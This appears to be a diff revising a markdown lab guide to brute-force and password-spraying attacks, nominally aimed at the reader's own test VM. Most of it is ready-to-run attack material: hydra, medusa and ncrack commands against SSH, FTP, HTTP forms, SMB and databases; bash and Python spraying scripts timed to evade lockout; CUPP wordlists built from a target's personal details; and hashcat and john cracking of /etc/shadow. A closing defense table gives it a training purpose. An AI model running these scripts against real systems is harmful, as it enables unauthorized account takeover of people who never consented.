@@ -2,38 +2,43 @@
 
 ## Overview
 
-Two approaches:
+Two approaches to credential attacks:
 
-- **Brute force**: Many passwords, one user. Loud, easy to detect.
-- **Password spraying**: Few passwords, many users. Quiet, harder to detect.
+- **Brute force**: Many passwords against one user. Loud, fast, easy to detect.
+- **Password spraying**: Few passwords against many users. Quiet, slow, harder to detect.
 
-Both against your **own services only**.
+**WARNING: Test only against your own services. Unauthorized access attempts are illegal.**
 
 ---
 
 ## 1. Install Tools
 
 ```bash
-sudo apt install -y hydra medusa crowbar ncrack
-pip install pwntools
+sudo apt install -y hydra medusa ncrack hashcat john
+```
+
+Verify installation:
+
+```bash
+hydra -h 2>&1 | head -3
+medusa --version
+ncrack --version
 ```
 
 ---
 
 ## 2. Set Up a Target for Testing
 
-### Install a vulnerable service on your VM
+### On your test VM — install and configure services
 
 ```bash
-# Target VM
 sudo apt install -y openssh-server vsftpd apache2
-sudo systemctl start ssh vsftpd apache2
+sudo systemctl enable --now ssh vsftpd apache2
 ```
 
 ### Create test users
 
 ```bash
-# Target VM
 sudo useradd -m testuser1
 sudo useradd -m testuser2
 sudo useradd -m admin
@@ -42,37 +47,81 @@ echo "testuser2:qwerty123" | sudo chpasswd
 echo "admin:admin123" | sudo chpasswd
 ```
 
----
-
-## 3. Hydra — The Standard
-
-### SSH brute force
+### Verify SSH is accessible
 
 ```bash
-# One user, wordlist of passwords
-hydra -l root -P /usr/share/wordlists/rockyou.txt.gz ssh://192.168.1.10
-
-# Multiple users, one password (spraying)
-hydra -L users.txt -p "Spring2024!" ssh://192.168.1.10
-
-# Multiple users, multiple passwords
-hydra -L users.txt -P passwords.txt ssh://192.168.1.10
-
-# With a specific port
-hydra -l admin -P passwords.txt ssh://192.168.1.10:2222
+ssh testuser1@localhost echo "SSH works"
+# Enter password123 — should print "SSH works"
 ```
 
-### FTP brute force
+### Create wordlists
+
+```bash
+# User list
+cat > users.txt <<EOF
+root
+admin
+testuser1
+testuser2
+user
+backup
+EOF
+
+# Password list
+cat > passwords.txt <<EOF
+password123
+admin123
+qwerty123
+Winter2024!
+Spring2024!
+Password1
+Welcome1
+letmein
+123456789
+EOF
+```
+
+---
+
+## 3. Hydra — Primary Brute Force Tool
+
+### SSH
+
+```bash
+# Single user, password list
+hydra -l testuser1 -P passwords.txt ssh://192.168.1.10
+
+# User list, single password (spraying)
+hydra -L users.txt -p "Winter2024!" ssh://192.168.1.10
+
+# User list, password list
+hydra -L users.txt -P passwords.txt ssh://192.168.1.10
+
+# Custom port, tune threads
+hydra -l admin -P passwords.txt -s 2222 -t 4 ssh://192.168.1.10
+
+# Verbose, save results
+hydra -l admin -P passwords.txt -o found-creds.txt -V ssh://192.168.1.10
+```
+
+### FTP
 
 ```bash
 hydra -L users.txt -P passwords.txt ftp://192.168.1.10
+
+# With specific port
+hydra -l admin -P passwords.txt -s 2121 ftp://192.168.1.10
 ```
 
-### HTTP form brute force
+### HTTP POST form
 
 ```bash
-# Find the form fields first with Burp or browser devtools
-hydra -l admin -P passwords.txt 192.168.1.10 http-post-form "/login.php:user=^USER^&pass=^PASS^:F=incorrect"
+# The syntax is: <url>:<form-body>:<failure-string>
+# Identify the failure string by intentionally submitting wrong creds and
+# checking the response page for text like "Invalid" or "incorrect"
+
+hydra -l admin -P passwords.txt 192.168.1.10 http-post-form \
+  "/login.php:user=^USER^&pass=^PASS^:Invalid"
 ```
 
 ### HTTP basic auth
@@ -87,259 +136,243 @@ hydra -l admin -P passwords.txt http-get://192.168.1.10/protected
 hydra -l root -P passwords.txt mysql://192.168.1.10
 ```
 
-### RDP (Windows)
+### PostgreSQL
 
 ```bash
-hydra -L users.txt -P passwords.txt rdp://192.168.1.10
+hydra -l postgres -P passwords.txt postgres://192.168.1.10
 ```
 
-### SMTP
+### SMB
 
 ```bash
-hydra -l admin -P passwords.txt smtp://192.168.1.10 -V
+hydra -l administrator -P passwords.txt smb://192.168.1.10
+```
+
+### Verify: test hydra against your SSH
+
+```bash
+hydra -l testuser1 -p "password123" ssh://192.168.1.10
+# Should show: [22][ssh] host: 192.168.1.10  login: testuser1  password: password123
 ```
 
 ---
 
-## 4. Medusa — Faster Than Hydra
+## 4. Medusa — Parallel Brute Force
+
+### SSH
 
 ```bash
-# SSH
 medusa -h 192.168.1.10 -U users.txt -P passwords.txt -M ssh
 
-# FTP
-medusa -h 192.168.1.10 -U users.txt -P passwords.txt -M ftp
-
-# HTTP form
-medusa -h 192.168.1.10 -U users.txt -P passwords.txt -M web-form \
-  -m FORM:"/login.php" -m DENY-SIGNAL:"incorrect"
+# With specific port and threads
+medusa -h 192.168.1.10 -U users.txt -P passwords.txt -M ssh -n 2222 -t 4
 ```
 
----
-
-## 5. Crowbar — For SSH Keys
+### FTP
 
 ```bash
-# Brute force SSH private keys
-crowbar -b sshkey -s 192.168.1.10/32 -u root -k /path/to/keylist
+medusa -h 192.168.1.10 -U users.txt -P passwords.txt -M ftp
+```
 
-# RDP
-crowbar -b rdp -s 192.168.1.10/32 -u admin -C /path/to/passwords
+### HTTP
+
+```bash
+medusa -h 192.168.1.10 -U users.txt -P passwords.txt -M http \
+  -m DIR:/login -m FORM:user=^USER^&pass=^PASS^ -m DENY-SIGNAL:"Invalid"
+```
+
+### Verify
+
+```bash
+medusa -h 192.168.1.10 -u testuser1 -p password123 -M ssh
+# Success message confirms medusa works
 ```
 
 ---
 
-## 6. Password Spraying Strategy
+## 5. Ncrack — High-Performance (from nmap project)
 
-The key to spraying: **one attempt per user per password, then wait.**
+```bash
+# SSH brute force
+ncrack -p ssh --user root -P passwords.txt 192.168.1.10
 
-### Spray with Hydra (loop with delays)
+# Multiple services
+ncrack -p ssh,ftp --user admin -P passwords.txt 192.168.1.10
+
+# User list, increase rate
+ncrack -p ssh -U users.txt -P passwords.txt --rate 5 192.168.1.10
+
+# Verbose output
+ncrack -v -p ssh -U users.txt -P passwords.txt 192.168.1.10
+```
+
+---
+
+## 6. Password Spraying — The Quiet Approach
+
+### Strategy: One password → all users → wait → next password
+
+### Spray with Hydra in a loop
 
 ```bash
 #!/bin/bash
-# Password spraying - slow and quiet
-
-USERS=("admin" "root" "testuser1" "testuser2" "jane" "john")
+# Password spraying — one password across all users, with delays
 TARGET="192.168.1.10"
-PASSWORDS=("Winter2024!" "Spring2024!" "Password1" "Welcome1" "Qwerty123")
+USERS="users.txt"
+PASSWORDS=("Winter2024!" "Spring2024!" "Summer2024!" "Password1" "Welcome1" "Qwerty123" "letmein" "admin123")
 
 for pass in "${PASSWORDS[@]}"; do
     echo "[*] Trying password: $pass"
-    for user in "${USERS[@]}"; do
-        echo "  -> $user"
-        hydra -l "$user" -p "$pass" ssh://$TARGET -t 1 -w 5 2>/dev/null | grep -q "success" && echo "    FOUND: $user:$pass"
-    done
-    # Wait between password attempts to avoid lockout
-    sleep 60
+    hydra -L "$USERS" -p "$pass" ssh://$TARGET -t 1 -w 2 -o spray-results.txt
+    sleep 45  # Wait between passwords to avoid lockout
 done
+
+echo "[+] Done. Found creds:"
+grep "login:" spray-results.txt
 ```
 
-### Spray with Python
+### Spray with Python (paramiko)
 
 ```python
+#!/usr/bin/env python3
 import paramiko
 import time
+import sys
 
-target = "192.168.1.10"
-users = ["admin", "root", "jane", "john", "testuser1"]
-passwords = ["Winter2024!", "Spring2024!", "Password1", "Welcome1"]
+target = sys.argv[1] if len(sys.argv) > 1 else "192.168.1.10"
+users = ["admin", "root", "testuser1", "testuser2", "jane", "john"]
+passwords = ["Winter2024!", "Spring2024!", "Password1", "Welcome1", "Qwerty123"]
 
 for pwd in passwords:
     print(f"[*] Trying password: {pwd}")
     for user in users:
-        client = paramiko.SSHClient()
-        client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
         try:
-            client.connect(target, username=user, password=pwd, timeout=5)
-            print(f"  [+] FOUND: {user}:{pwd}")
+            client = paramiko.SSHClient()
+            client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+            client.connect(target, username=user, password=pwd, timeout=5, banner_timeout=5)
+            print(f"    [+] FOUND: {user}:{pwd}")
             client.close()
-        except:
-            pass
+        except paramiko.AuthenticationException:
+            pass  # Wrong password — expected
+        except Exception as e:
+            print(f"    [-] Error: {e}")
     time.sleep(60)
 ```
 
+Save as `spray.py`, install dependency: `pip install paramiko`, run: `python3 spray.py 192.168.1.10`
+
 ---
 
-## 7. Generate Password Lists
+## 7. Wordlist Generation
 
-### Based on target info (custom wordlists)
+### CUPP (Common User Passwords Profiler)
 
 ```bash
-# Install CUPP (Common User Passwords Profiler)
 git clone https://github.com/Mebus/cupp.git
 cd cupp
 python3 cupp.py -i
-# Answer questions about the target (name, birthdate, pet, etc.)
-# Outputs a personalized wordlist
+# Answer questions about the target (name, birthdate, pet, partner, etc.)
+# Outputs a personalized wordlist tailored to the target
 ```
 
-### Rule-based with hashcat
+### Hashcat rule-based mutations
 
 ```bash
-# Take a base wordlist and apply mutation rules
-hashcat --force --stdout base-words.txt -r /usr/share/hashcat/rules/best64.rule > mutated.txt
-```
+# Apply mutation rules to a base wordlist
+hashcat --stdout base-words.txt -r /usr/share/hashcat/rules/best64.rule > mutated.txt
 
-### Common patterns
-
-```bash
-# Generate seasonal passwords
-for year in $(seq 2020 2026); do
-    for season in Spring Summer Fall Winter; do
-        echo "${season}${year}!"
-        echo "${season}${year}123"
-    done
+# Generate seasonal password patterns
+for year in 2020 2021 2022 2023 2024 2025 2026; do
+    echo "Spring${year}!"
+    echo "Summer${year}!"
+    echo "Fall${year}!"
+    echo "Winter${year}!"
+    echo "${year}${year}"
 done > seasonal.txt
-```
 
-### Keyboard walks
-
-```bash
-for pattern in "qwerty123" "asdfgh123" "zxcvbn123" "1q2w3e4r" "qazwsx"; do
-    echo "$pattern"
-    echo "${pattern^}"  # Capitalize
-done > keyboard.txt
+# Keyboard walks
+echo "qwerty123" > keyboard.txt
+echo "qwerty" >> keyboard.txt
+echo "asdfgh123" >> keyboard.txt
+echo "zxcvbn123" >> keyboard.txt
+echo "1q2w3e4r" >> keyboard.txt
 ```
 
 ---
 
 ## 8. Detect Account Lockout
 
-Most systems lock after N failed attempts. Test lockout threshold:
-
 ```bash
-# Test lockout on SSH
+# Test lockout threshold on SSH
 for i in $(seq 1 10); do
-    hydra -l testuser1 -p "wrongpassword$i" ssh://192.168.1.10 -t 1
+    hydra -l testuser1 -p "wrongpassword$i" ssh://192.168.1.10 -t 1 -w 2 2>/dev/null
     sleep 1
 done
 
-# Now try the real password - if it fails, lockout is active
-# If it works, no lockout exists
+# Now try the real password — if it fails, lockout is active
+hydra -l testuser1 -p "password123" ssh://192.168.1.10 -t 1 2>/dev/null
+# If failed: lockout exists → slow your spray down
+# If success: no lockout → brute force speed is limited only by rate
 ```
 
-### Bypass lockout with slow spraying
+### Check login failures on the target
 
 ```bash
-# One password per hour across all users
-for pass in $(cat passwords.txt); do
-    hydra -L users.txt -p "$pass" ssh://192.168.1.10 -t 1
-    sleep 3600  # Wait 1 hour
-done
+# See failed SSH attempts
+sudo journalctl -u ssh --since "10 minutes ago" | grep "Failed password"
+
+# Or check auth log
+sudo tail -50 /var/log/auth.log | grep "Failed password"
 ```
 
 ---
 
-## 9. Full Automation Script
+## 9. Offline Cracking (Hashcat + John)
+
+When you have password hashes (e.g., /etc/shadow), crack offline:
+
+### John the Ripper
 
 ```bash
-#!/bin/bash
-# Password spraying lab against your own service
+# Unshadow and crack
+unshadow /etc/passwd /etc/shadow > hashes.txt
+john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt
+john --show hashes.txt
+```
 
-TARGET=$1
-if [ -z "$TARGET" ]; then
-    echo "Usage: $0 TARGET_IP"
-    echo "Example: $0 192.168.1.10"
-    exit 1
-fi
+### Hashcat
 
-echo "======================================"
-echo "Password Spraying Lab"
-echo "Target: $TARGET"
-echo "======================================"
+```bash
+# Crack MD5 (mode 0)
+hashcat -m 0 -a 0 hashes.txt /usr/share/wordlists/rockyou.txt
 
-# Create test wordlists
-echo "admin" > users.txt
-echo "root" >> users.txt
-echo "testuser" >> users.txt
-echo "user" >> users.txt
-echo "backup" >> users.txt
+# Brute force with mask attack (8-char lowercase+digits)
+hashcat -m 0 -a 3 hashes.txt ?l?l?l?l?l?l?d?d
 
-echo "Winter2024!" > passwords.txt
-echo "Spring2024!" >> passwords.txt
-echo "Password1" >> passwords.txt
-echo "Welcome1" >> passwords.txt
-echo "Admin123" >> passwords.txt
-echo "Qwerty123" >> passwords.txt
-echo "letmein" >> passwords.txt
-echo "123456789" >> passwords.txt
-
-echo ""
-echo "[*] Target info:"
-nmap -sV -p 22,21,80 $TARGET 2>/dev/null | grep open
-
-echo ""
-echo "[*] Starting SSH spray (1 attempt/user/password)..."
-for pass in $(cat passwords.txt); do
-    echo "  Trying: $pass"
-    hydra -L users.txt -p "$pass" ssh://$TARGET -t 1 -w 3 2>/dev/null | grep -E "(success|host)"
-    sleep 2
-done
-
-echo ""
-echo "[*] Starting FTP spray..."
-for pass in $(cat passwords.txt); do
-    echo "  Trying: $pass"
-    hydra -L users.txt -p "$pass" ftp://$TARGET -t 1 -w 3 2>/dev/null | grep -E "(success|host)"
-    sleep 2
-done
-
-echo ""
-echo "[*] Done."
+# General shadow cracking (Linux SHA-512 crypt = mode 1800)
+hashcat -m 1800 -a 0 shadow_hash.txt /usr/share/wordlists/rockyou.txt
 ```
 
 ---
 
-## 10. Defense Comparison
+## Defense / Comparison
 
-| Defense | Stops brute force | Stops spraying | Notes |
+| Defense | Brute force | Spraying | Notes |
 |---|---|---|---|
-| Account lockout (3-5 attempts) | Yes | Partial | Spraying bypasses if slow enough |
-| Rate limiting (per IP) | Yes | Yes | Blocks after N requests/minute |
-| CAPTCHA | Yes | Yes | Effective but annoying |
-| Fail2ban | Yes | Yes | Bans IP after N failures |
-| 2FA/MFA | Yes (password alone useless) | Yes | Best defense |
-| Strong password policy | Partial | Partial | Only makes cracking harder |
-| SSH keys (no passwords) | Yes | Yes | Eliminates password auth entirely |
-
----
-
-## Tools Summary
-
-| Tool | Best for |
-|---|---|
-| `hydra` | Fast parallel brute force (SSH, FTP, HTTP, many more) |
-| `medusa` | Parallel brute force, sometimes faster than hydra |
-| `crowbar` | SSH key brute force, RDP |
-| `ncrack` | High-performance cracking (RDP, SSH, Telnet) |
-| `CUPP` | Custom wordlist generation based on OSINT |
+| Account lockout (3-5 failures) | Stops | Partial | Spraying bypases if slow enough (1 attempt/user/cycle) |
+| Rate limiting (per source IP) | Stops | Stops | Best if per-credential, not just per-connection |
+| Fail2ban | Stops | Partial | Bans after N failures from same IP |
+| CAPTCHA on login form | Stops | Stops | Inconvenient but effective |
+| MFA / 2FA | Stops both | Stops both | Password alone is useless |
+| SSH key-only auth | Stops both | Stops both | Eliminates password attack surface |
+| Strong password policy | Slows | Slows | Only makes cracking take longer |
 
 ---
 
 ## Security Notes
 
-- **Password spraying is how real breaches happen** — it's quiet and bypasses lockout
-- **Fail2ban** blocks IPs, not attacks — attackers rotate IPs (proxies, botnets)
-- **2FA makes password attacks worthless**
-- **SSH keys > passwords** — disable password auth on SSH
-- After the lab: run `journalctl -u ssh` on your target to see the failed login attempts in real-time
+- Password spraying is how real breaches happen — quiet, patient, distributed
+- Fail2ban bans IPs, not attacks — attackers rotate IPs via proxies/botnets
+- **2FA/MFA makes password attacks worthless** — deploy it everywhere
+- Disable password auth on SSH: `PasswordAuthentication no` in `/etc/ssh/sshd_config`
+- After the lab: run `journalctl -u ssh --since "1 hour ago" | grep "Failed" | wc -l` to see how noisy a real attack is
